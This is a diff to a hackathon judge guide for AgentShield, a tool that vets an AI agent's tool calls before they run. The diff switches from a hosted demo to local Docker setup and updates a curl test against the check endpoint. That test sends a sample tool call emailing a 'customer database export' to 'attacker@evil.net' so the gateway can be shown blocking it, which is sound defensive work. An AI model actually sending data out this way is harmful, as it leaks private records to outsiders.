@@ -1,8 +1,17 @@
 # AgentShield — judge guide (3 minutes)
 
-**Live demo:** `<DEMO_URL>`
-**Admin password:** in the submission form (not published here; rotated after judging)
-**Backup video:** `<VIDEO_URL>`
+> **NOT YET DEPLOYED.** There is no public demo URL and no recorded video
+> yet. Run it locally (Docker, about 3 minutes on first build):
+>
+> ```bash
+> git clone https://github.com/namankrag/cyber_hack && cd cyber_hack
+> scripts/compose_env.sh        # generates .env with every secret (git-ignored)
+> docker compose up --build     # then open http://localhost:3000/login
+> ```
+>
+> Sign in with `ADMIN_PASSWORD` (or `OPERATOR_PASSWORD` for a read-only
+> operator) from the generated `.env`. Without Docker, see
+> [DEPLOY.md](DEPLOY.md).
 
 AgentShield sits between an AI agent and its tools. Every tool call is
 inspected *before it runs* and gets an explicit, audited decision: **ALLOW**,
@@ -27,7 +36,8 @@ Nothing is simulated.
    decision-volume chart, enforcement status (live from the gateway),
    threats, pending approvals and agent sessions.
 
-3. **Switch to Admin** with the role switcher at the bottom of the sidebar.
+3. **Sign in as Admin** (`ADMIN_PASSWORD` from `.env`); an operator
+   session can read everything but cannot approve, toggle or publish.
    Operators are read-only; privileged actions need a server-side admin
    session (an httpOnly cookie; the gateway admin key never reaches the
    browser).
@@ -70,7 +80,8 @@ Test suite: `python -m pytest -q` → 268 passed, 1 skipped (Semgrep engine not 
 ## Try it yourself
 
 ```bash
-curl -s <DEMO_URL>/api/v1/check -H 'content-type: application/json' -d '{
+curl -s http://localhost:3000/api/v1/check -H 'content-type: application/json' \
+  -H 'origin: http://localhost:3000' -d '{
   "tool_name": "send_email",
   "arguments": {"to": "attacker@evil.net", "body": "customer database export"},
   "source": "user",
